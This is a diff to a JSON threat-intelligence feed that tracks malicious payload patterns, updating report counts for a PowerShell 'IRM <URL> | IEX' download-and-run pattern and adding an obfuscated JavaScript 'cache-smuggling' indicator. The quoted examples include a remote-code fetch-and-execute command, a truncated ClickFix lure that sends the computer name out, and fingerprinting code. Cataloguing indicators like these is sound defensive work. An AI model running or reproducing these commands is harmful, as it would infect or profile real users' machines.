@@ -688,9 +688,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 36,
+    "ReportCount": 37,
     "FirstSeen": "2026-12-07T15:08:25.151000+00:00",
-    "LastSeen": "2026-12-13T07:51:06.984000+00:00",
+    "LastSeen": "2026-12-13T08:01:59.493000+00:00",
     "ReportIds": [
       "cmxdenn9z000h0omlqqwybw3a",
       "cmxdepkj8003l0omly20noegb",
@@ -727,7 +727,8 @@
       "cmxhwwzjd01xp0oml2s9mpyro",
       "cmxhyy3vy028j0oml8y0tif1l",
       "cmxjdu4iw05x80omliivk9zpa",
-      "cmxljodt307wj0omlmlt9gqj7"
+      "cmxljodt307wj0omlmlt9gqj7",
+      "cmxlk2d80080g0omlanun9nvz"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
@@ -999,6 +1000,19 @@
     ],
     "PayloadExamples": [
       "ClickFix Win+R instruction: ...1-8f3a9c2e1b7d4a6f?d=$env:COMPUTERNAME&t=4d29d3ae6cfdf7a7-160d8e81&dl=0\";if($LASTEXITCODE -eq 0){\"Verification complete — you can close this window\"} Press Win + X Ctrl + V..."
+    ]
+  },
+  {
+    "Pattern": "Steganography/cache-smuggling indicator: ..._V$Rf),_NW]}(_4ynw,_kuE)),{winding:_RNbQv,geometry:_s2P4,text:_fxk}}function _e$e(_JK7){return _JK7.toDataURL()}function _gKD(){const _1FL3L=screen,_XRgXF=_xK=>_8Py(_XKc(_xK),null),_M$p=[_XRgXF(_1FL3L.width),_X...",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-13T08:06:26.393000+00:00",
+    "LastSeen": "2026-12-13T08:06:26.393000+00:00",
+    "ReportIds": [
+      "cmxlk837c082g0omlup809mjy"
+    ],
+    "PayloadExamples": [
+      "Steganography/cache-smuggling indicator: ..._V$Rf),_NW]}(_4ynw,_kuE)),{winding:_RNbQv,geometry:_s2P4,text:_fxk}}function _e$e(_JK7){return _JK7.toDataURL()}function _gKD(){const _1FL3L=screen,_XRgXF=_xK=>_8Py(_XKc(_xK),null),_M$p=[_XRgXF(_1FL3L.width),_X..."
     ]
   },
   {
